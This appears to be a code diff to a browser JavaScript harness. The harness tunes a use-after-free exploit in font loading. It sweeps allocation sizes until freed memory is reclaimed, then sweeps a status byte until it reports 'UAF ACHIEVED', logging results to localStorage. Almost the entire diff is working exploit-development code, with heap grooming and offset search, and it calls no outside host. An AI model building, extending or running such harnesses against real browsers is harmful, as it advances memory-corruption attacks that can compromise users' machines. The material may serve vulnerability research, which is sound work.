@@ -303,9 +303,48 @@
 
   var ALL = [];
 
+  function persist(tag) {
+    try {
+      localStorage.setItem("uaf1404", JSON.stringify({
+        when: new Date().toISOString(),
+        ua: navigator.userAgent,
+        tag: tag || "partial",
+        runs: ALL
+      }));
+    } catch (e) { /* storage full or blocked */ }
+  }
+
+  function makeSizes() {
+    if (Q.get("wide") !== "1") return SIZES.slice();
+    var from = hexArg("from", 0x80);
+    var to = hexArg("to", 0x180);
+    var step = hexArg("step", 8);
+    var out = [];
+    for (var s = from; s <= to; s += step) out.push(s);
+    return out;
+  }
+
+  function oneLine(r) {
+    var s = "  sizeof=0x" + r.sizeOf.toString(16) + " fired=" + r.fired +
+      " fonts=" + r.fontCount;
+    if (r.timedOut) s += " TIMEOUT";
+    if (r.loadError) s += " ERR";
+    if (r.firedError) s += " SPRAYERR";
+    s += " rc=" + r.reclaimed.length;
+    if (r.reclaimed.length) {
+      s += " [" + r.reclaimed.map(function (x) {
+        return "#" + x.index + ":" + x.refcount;
+      }).join(" ") + "]";
+    }
+    if (r.unicodeRanges.length) s += " ur=[" + r.unicodeRanges.join(",") + "]";
+    return s;
+  }
+
   async function run() {
     say("running", "run");
     lines.length = 0;
+    ALL.length = 0;
+
     log("=== stage 0: capabilities ===");
     var caps = stage0();
     for (var i = 0; i < caps.length; i++) {
@@ -315,6 +354,7 @@
     var sweep = Q.get("sweep") === "1";
     var single = { size: hexArg("size", 0xb8), status: hexArg("status", 0x7a) };
     var timeoutMs = parseInt(Q.get("timeout") || "3000", 10);
+    var sweepTimeout = parseInt(Q.get("stimeout") || "900", 10);
 
     log("");
     log("=== stage 0b: which local families resolve ===");
@@ -323,7 +363,8 @@
     var probes = forced ? [forced] : FAMILIES;
     for (var pi = 0; pi < probes.length; pi++) {
       var pr = await probeFamily(probes[pi], Math.min(timeoutMs, 1500));
-      log("  " + pr.family + ": " + (pr.ok ? "resolves, " + pr.count + " face(s)" : "no (" + (pr.error || "0 faces") + ")"));
+      log("  " + pr.family + ": " +
+        (pr.ok ? "resolves, " + pr.count + " face(s)" : "no (" + (pr.error || "0 faces") + ")"));
       if (pr.ok && picked === null) picked = pr.family;
     }
     if (picked === null) {
@@ -334,56 +375,85 @@
     }
     log("  -> using " + picked);
 
+    var sizes = sweep ? makeSizes() : [single.size];
+
     log("");
-    log("=== stage 1: " + (sweep ? "size sweep" : "single attempt") + " ===");
+    log("=== stage 1: " + (sweep ? "size sweep, " + sizes.length + " sizes" : "single attempt") +
+      " (status=0x" + single.status.toString(16) + ") ===");
 
-    if (!sweep) {
-      var one = await attempt(single.size, single.status, timeoutMs, picked);
-      ALL.push(one);
-      log("  " + fmt(one));
-      log("  -> " + verdict(one));
-    } else {
-      for (var si = 0; si < SIZES.length; si++) {
-        var r = await attempt(SIZES[si], single.status, timeoutMs, picked);
-        ALL.push(r);
-        log("  " + fmt(r));
-        log("    -> " + verdict(r));
-      }
-    }
-
+    var t0 = Date.now();
     var best = null;
-    for (var ai = 0; ai < ALL.length; ai++) {
-      if (ALL[ai].reclaimed.length && (best === null || ALL[ai].fontCount === 2)) {
-        best = ALL[ai];
+
+    for (var si = 0; si < sizes.length; si++) {
+      var r = await attempt(sizes[si], single.status, sweep ? sweepTimeout : timeoutMs, picked);
+      ALL.push(r);
+      log(oneLine(r));
+      persist("stage1");
+      if (r.reclaimed.length > 0 && best === null) {
+        best = r;
+        log("    ^ reclaim here");
+        if (!sweep) break;
+      }
+    }
+    log("  stage 1 took " + (Date.now() - t0) + "ms");
+
+    if (best === null) {
+      for (var bi2 = 0; bi2 < ALL.length; bi2++) {
+        if (ALL[bi2].reclaimed.length > 0) { best = ALL[bi2]; break; }
       }
     }
 
-    log("");
     if (best === null) {
-      log("=== RESULT: no reclaim on any tried size. the UAF did not land. ===");
-      say("no UAF at these sizes", "bad");
-    } else {
-      log("=== RESULT: reclaim at sizeof=0x" + best.sizeOf.toString(16) +
-        " (refcount moved on " + best.reclaimed.length + " buffers) ===");
-      log("    next: pin m_status by sweeping ?status= at that size");
-      say("reclaim at 0x" + best.sizeOf.toString(16), "ok");
+      log("");
+      log("=== RESULT: no reclaim at any tried size ===");
+      log("    the free either did not happen or landed in a size class not covered.");
+      log("    next: ?auto=1&sweep=1&wide=1 to cover 0x80..0x180.");
+      say("no reclaim", "bad");
+      persist("done-noreclaim");
+      return;
     }
 
-    try {
-      localStorage.setItem("uaf1404", JSON.stringify({
-        when: new Date().toISOString(),
-        ua: navigator.userAgent,
-        caps: caps,
-        runs: ALL
-      }));
+    log("");
+    log("=== RESULT: reclaim at sizeof=0x" + best.sizeOf.toString(16) + " ===");
+
+    /* the size is pinned. now find the status byte that makes the load resolve. */
+    log("");
+    log("=== stage 2: status sweep at sizeof=0x" + best.sizeOf.toString(16) + " ===");
+    var win = null;
+    for (var ti = 0; ti < STATUSES.length; ti++) {
+      var r2 = await attempt(best.sizeOf, STATUSES[ti], Math.max(timeoutMs, 2500), picked);
+      ALL.push(r2);
+      log(oneLine(r2));
+      persist("stage2");
+      var hasDefault = false;
+      for (var ui = 0; ui < r2.unicodeRanges.length; ui++) {
+        if (r2.unicodeRanges[ui] === "U+0-10FFFF") hasDefault = true;
+      }
+      if (r2.fontCount === 2 && hasDefault) {
+        win = r2;
+        log("    ^ both conditions met");
+        break;
+      }
+    }
+
+    if (win !== null) {
       log("");
-      log("saved to localStorage[uaf1404]");
-    } catch (e) {
-      log("localStorage write failed: " + e.message);
+      log("=== UAF ACHIEVED ON THIS BUILD ===");
+      log("  sizeof = 0x" + win.sizeOf.toString(16));
+      log("  m_status = 0x" + win.statusOff.toString(16));
+      log("  refcount offset 8, buffers reclaimed: " + win.reclaimed.length);
+      say("UAF ACHIEVED", "ok");
+      persist("done-uaf");
+    } else {
+      log("");
+      log("=== size pinned, status not found in the tried set ===");
+      log("    next: ?size=0x" + best.sizeOf.toString(16) + "&status=<candidate>");
+      say("size 0x" + best.sizeOf.toString(16) + ", status unknown", "run");
+      persist("done-partial");
     }
 
     if (resultsEl) {
-      resultsEl.textContent = ALL.map(fmt).join("\n");
+      resultsEl.textContent = ALL.map(oneLine).join("\n");
     }
   }
 
